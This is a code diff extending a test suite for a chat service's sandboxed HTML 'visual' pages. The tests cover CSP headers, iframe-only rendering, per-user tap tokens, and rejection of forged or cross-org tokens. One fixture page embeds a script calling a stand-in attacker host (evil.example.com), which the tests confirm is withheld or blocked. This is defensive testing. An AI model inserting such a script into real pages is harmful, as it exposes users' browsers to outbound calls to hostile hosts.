@@ -9,14 +9,24 @@ import * as Layer from "effect/Layer";
 import { HttpClient, HttpClientRequest, HttpRouter } from "effect/http";
 import {
   KIN_VISUAL_LIBRARIES,
+  KIN_VISUAL_OPEN,
   KIN_VISUAL_OUTER_DOCUMENT,
   kinVisualContentSecurityPolicy,
+  kinVisualOuterDocument,
+  KIN_VISUAL_FRAMED_GUARD,
 } from "@t3tools/shared/kinVisual";
+import * as SqlClient from "effect/sql/SqlClient";
 import { MCP_APP_MAX_HTML_BYTES } from "@t3tools/shared/mcpApp";
 import serverPackage from "../package.json" with { type: "json" };
 import { ASSET_ROUTE_PREFIX, issueAssetUrl } from "./assets/AssetAccess.ts";
 
-import { AuthKinChatScope, AuthSessionId, KinOrgId, KinPersonId } from "@t3tools/contracts";
+import {
+  AuthKinChatScope,
+  AuthSessionId,
+  KinChatError,
+  KinOrgId,
+  KinPersonId,
+} from "@t3tools/contracts";
 import * as Option from "effect/Option";
 import * as NodeCrypto from "@effect/platform-node/NodeCrypto";
 import * as NativeAppIconResolver from "./assets/NativeAppIconResolver.ts";
@@ -33,6 +43,8 @@ import { base64UrlEncode } from "./auth/utils.ts";
 import { KinChatService } from "./kin/chat/KinChatService.ts";
 import { KinIdentity } from "./kin/chat/KinIdentity.ts";
 import { KinVisualHosts } from "./kin/chat/KinVisualHosts.ts";
+import { mintVisualTap } from "./kin/chat/visualTap.ts";
+import * as Sqlite from "./persistence/Sqlite.ts";
 import { KinServer, type Services as KinServices } from "./kin/KinServer.ts";
 
 import * as ServerConfig from "./config.ts";
@@ -61,19 +73,31 @@ describe("Kin chat file URLs", () => {
       const visualHtml = `<!doctype html><title>t</title><img src="kin-file:${kinFileId}"><img src="kin-file:kin-chat-elsewhere"><a href="kin-file:${documentId}">PDF</a><audio src="kin-file:${audioId}"></audio><script>fetch("https://evil.example.com")</script>`;
       yield* fs.writeFileString(`${config.attachmentsDir}/${visualId}.html`, visualHtml);
       const allowedHosts: Array<string> = [];
+      // Sealed for most of this test; the end opens it as a company that never sealed would be.
+      const seal = { on: true };
+      const sourcesFail = { on: false };
       const member = AuthSessionId.make("member-session");
+      const memberB = AuthSessionId.make("member-b-session");
       const outsider = AuthSessionId.make("outsider-session");
       // Sessions in force, and the people whose chat holds the file.
-      const active = new Set<string>([member, outsider]);
-      const inChat = new Set<string>([member]);
+      const active = new Set<string>([member, memberB, outsider]);
+      const inChat = new Set<string>([member, memberB]);
       const signerContext = yield* Layer.build(
         AssetSigner.layer.pipe(
           Layer.provideMerge(ServerSecretStore.layer),
           Layer.provide(NodeCrypto.layer),
         ),
       );
+      // Each page's outside media decision, as the K286 table keeps it.
+      const db = yield* Layer.build(Sqlite.layerMemory);
+      const sql = Context.get(db, SqlClient.SqlClient);
+      yield* sql`CREATE TABLE kin_visual_outside (org_id TEXT NOT NULL, attachment_id TEXT NOT NULL,
+        load TEXT NOT NULL, PRIMARY KEY (org_id, attachment_id))`;
+      yield* sql`INSERT INTO kin_visual_outside (org_id, attachment_id, load)
+        VALUES (${orgId}, ${visualId}, 'auto')`;
       const kin = yield* Layer.build(
         Layer.mergeAll(
+          Layer.succeedContext(db),
           Layer.mock(KinIdentity)({
             owner: { _tag: "person", orgId, personId: KinPersonId.make("owner") },
             isAgentThread: () => false,
@@ -91,16 +115,23 @@ describe("Kin chat file URLs", () => {
                   people.some((person) => inChat.has(person.personId)),
               ),
             visualSources: () =>
-              Effect.succeedSome({
-                orgId,
-                files: [
-                  { attachmentId: kinFileId, mimeType: "image/png" },
-                  { attachmentId: documentId, mimeType: "application/pdf" },
-                  { attachmentId: audioId, mimeType: "audio/mpeg; charset=binary" },
-                ],
-              }),
+              sourcesFail.on
+                ? Effect.fail(
+                    new KinChatError({ reason: "unavailable", message: "Invented outage." }),
+                  )
+                : Effect.succeedSome({
+                    orgId,
+                    files: [
+                      { attachmentId: kinFileId, mimeType: "image/png" },
+                      { attachmentId: documentId, mimeType: "application/pdf" },
+                      { attachmentId: audioId, mimeType: "audio/mpeg; charset=binary" },
+                    ],
+                  }),
           }),
-          Layer.mock(KinVisualHosts)({ served: () => Effect.succeed(allowedHosts) }),
+          Layer.mock(KinVisualHosts)({
+            served: (_orgId: KinOrgId, decided = true) =>
+              Effect.succeed(!decided || seal.on ? allowedHosts : KIN_VISUAL_OPEN),
+          }),
         ),
       );
       const layerRouteServices = Layer.mergeAll(
@@ -222,9 +253,10 @@ describe("Kin chat file URLs", () => {
       const page = Effect.fn("test.fetchVisual")(function* (
         query: string,
         headers: Record<string, string> = {},
+        url = visualUrl,
       ) {
         const response = yield* client.execute(
-          HttpClientRequest.get(`${visualUrl}${query}`).pipe(HttpClientRequest.setHeaders(headers)),
+          HttpClientRequest.get(`${url}${query}`).pipe(HttpClientRequest.setHeaders(headers)),
         );
         expect(response.headers["permissions-policy"]).toBe(
           "camera=(), microphone=(), geolocation=(), display-capture=(), usb=(), bluetooth=(), payment=()",
@@ -253,14 +285,20 @@ describe("Kin chat file URLs", () => {
       });
       expect(outer.body).not.toContain("evil.example.com");
       // Asked for outside a frame, the page is not handed over: nothing would hold its navigation.
-      expect(yield* page("?frame=1")).toEqual(outer);
       expect(yield* page("", { "sec-fetch-dest": "iframe" })).toEqual(outer);
       expect(yield* page("?frame=1", { "sec-fetch-dest": "document" })).toEqual(outer);
       const inner = yield* page("?frame=1", { "sec-fetch-dest": "iframe" });
       expect(inner).toMatchObject({ ...sealed, policy: kinVisualContentSecurityPolicy("page") });
       expect(inner.policy).toContain("connect-src 'none'");
+      // A frame on a plain-http host (a phone on the LAN) sends no Sec-Fetch-Dest at all, and nor
+      // does a tab opening the URL there; so the page writes its markup only inside a frame.
+      expect(yield* page("?frame=1")).toEqual(inner);
+      const write = `<script>${KIN_VISUAL_FRAMED_GUARD}document.write(`;
+      expect(inner.body.lastIndexOf("<script>")).toBe(inner.body.lastIndexOf(write));
+      // Nothing of the agent's lands ahead of the prelude: only our doctype, then our two scripts.
+      expect(inner.body.startsWith('<!doctype html><script>(function(){"use strict";')).toBe(true);
+      expect(inner.body.split("<script>").length).toBe(3);
       // The agent's markup reaches the parser only through the prelude's document.write.
-      const write = "<script>document.write(";
       const [markup] = JSON.parse(
         `[${inner.body.slice(inner.body.lastIndexOf(write) + write.length, -")</script>".length)}]`,
       ) as [string, string];
@@ -285,6 +323,88 @@ describe("Kin chat file URLs", () => {
       const widened = (yield* page("?frame=1", { "sec-fetch-dest": "iframe" })).policy ?? "";
       expect(widened).toBe(kinVisualContentSecurityPolicy("page", ["tiles.example.com"]));
       expect(widened).toContain("script-src 'unsafe-inline' 'unsafe-eval' 'self';");
+      // Open, the page and its own policy take any https source, and the outer frame is unchanged.
+      seal.on = false;
+      const opened = yield* page("?frame=1", { "sec-fetch-dest": "iframe" });
+      expect(opened.policy).toBe(kinVisualContentSecurityPolicy("page", KIN_VISUAL_OPEN));
+      expect(opened.body).toContain(',"https:")</script>');
+      expect((yield* page("")).policy).toBe(kinVisualContentSecurityPolicy("outer"));
+      expect((yield* page("")).body).toBe(KIN_VISUAL_OUTER_DOCUMENT);
+
+      // Built after an outside read: served with nothing from outside, open or sealed, and the
+      // outer document says it waits, until someone who sees it taps.
+      yield* sql`UPDATE kin_visual_outside SET load = 'tap' WHERE attachment_id = ${visualId}`;
+      const closed = kinVisualContentSecurityPolicy("page", []);
+      for (const on of [false, true]) {
+        seal.on = on;
+        const waiting = yield* page("?frame=1", { "sec-fetch-dest": "iframe" });
+        expect(waiting.policy).toBe(closed);
+        expect(waiting.policy).toContain("connect-src 'none'");
+        // None of the page is sent before a tap, so none of its script can run.
+        expect(waiting.body).toBe("<!doctype html><title>Waiting</title>");
+        expect(waiting.body).not.toContain("evil.example.com");
+        expect((yield* page("")).body).toBe(kinVisualOuterDocument(true));
+      }
+      // A taps: their token, on their own page address, opens it for them alone.
+      const frame = { "sec-fetch-dest": "iframe" };
+      const tapOf = (reader: AuthSessionId) =>
+        mintVisualTap(signer, { orgId, attachmentId: visualId, reader });
+      const aTap = `&tap=${encodeURIComponent(yield* tapOf(member))}`;
+      seal.on = false;
+      expect((yield* page(`?frame=1${aTap}`, frame)).policy).toBe(
+        kinVisualContentSecurityPolicy("page", KIN_VISUAL_OPEN),
+      );
+      expect((yield* page(`?${aTap.slice(1)}`)).body).toBe(KIN_VISUAL_OUTER_DOCUMENT);
+      // B, in the same chat, still gets the waiting page: with no tap, and with A's.
+      const bUrl = yield* mint(visualId, memberB, "text/html");
+      for (const query of ["?frame=1", `?frame=1${aTap}`]) {
+        const b = yield* page(query, frame, bUrl);
+        expect(b.policy).toBe(closed);
+        expect(b.policy).toContain("connect-src 'none'");
+      }
+      expect((yield* page(`?${aTap.slice(1)}`, {}, bUrl)).body).toBe(kinVisualOuterDocument(true));
+      // A guest link's session tapping opens nothing for A or B.
+      const guestTap = `&tap=${encodeURIComponent(yield* tapOf(AuthSessionId.make("guest-session")))}`;
+      expect((yield* page(`?frame=1${guestTap}`, frame)).policy).toBe(closed);
+      expect((yield* page(`?frame=1${guestTap}`, frame, bUrl)).policy).toBe(closed);
+      // A forged or other page's token opens nothing either.
+      expect((yield* page(`?frame=1${aTap}x`, frame)).policy).toBe(closed);
+      // Nor does A's tap signed for another company, on this page and A's own address.
+      const otherOrgTap = yield* mintVisualTap(signer, {
+        orgId: KinOrgId.make("other-org"),
+        attachmentId: visualId,
+        reader: member,
+      });
+      expect((yield* page(`?frame=1&tap=${encodeURIComponent(otherOrgTap)}`, frame)).policy).toBe(
+        closed,
+      );
+      // Sealed, A's tap gives A the owner's allowed hosts only.
+      seal.on = true;
+      expect((yield* page(`?frame=1${aTap}`, frame)).policy).toBe(
+        kinVisualContentSecurityPolicy("page", ["tiles.example.com"]),
+      );
+      // Nothing was stored: the page still waits for everyone without their own tap.
+      expect((yield* page("?frame=1", frame)).policy).toBe(closed);
+      // A page with no kept decision (made before they were kept) is shown as it always was:
+      // the owner's allowed hosts only, sealed or not, and nothing to tap.
+      yield* sql`DELETE FROM kin_visual_outside WHERE attachment_id = ${visualId}`;
+      for (const on of [true, false]) {
+        seal.on = on;
+        const old = yield* page("?frame=1", frame);
+        expect(old.policy).toBe(kinVisualContentSecurityPolicy("page", ["tiles.example.com"]));
+        expect(old.body).not.toBe("<!doctype html><title>Waiting</title>");
+        expect((yield* page("")).body).toBe(KIN_VISUAL_OUTER_DOCUMENT);
+      }
+      // A sources lookup that fails serves the page as one that waits: none of it is sent.
+      sourcesFail.on = true;
+      const unread = yield* page("?frame=1", frame);
+      expect(unread.policy).toBe(closed);
+      expect(unread.body).toBe("<!doctype html><title>Waiting</title>");
+      expect((yield* page("")).body).toBe(kinVisualOuterDocument(true));
+      sourcesFail.on = false;
+      // The rest of this test serves the page as one that never waited.
+      yield* sql`INSERT INTO kin_visual_outside (org_id, attachment_id, load)
+        VALUES (${orgId}, ${visualId}, 'auto')`;
       const mailUrl = yield* mint(mailId, member, "text/html");
       const mailed = yield* client.execute(HttpClientRequest.get(mailUrl));
       expect(mailed.status).toBe(200);
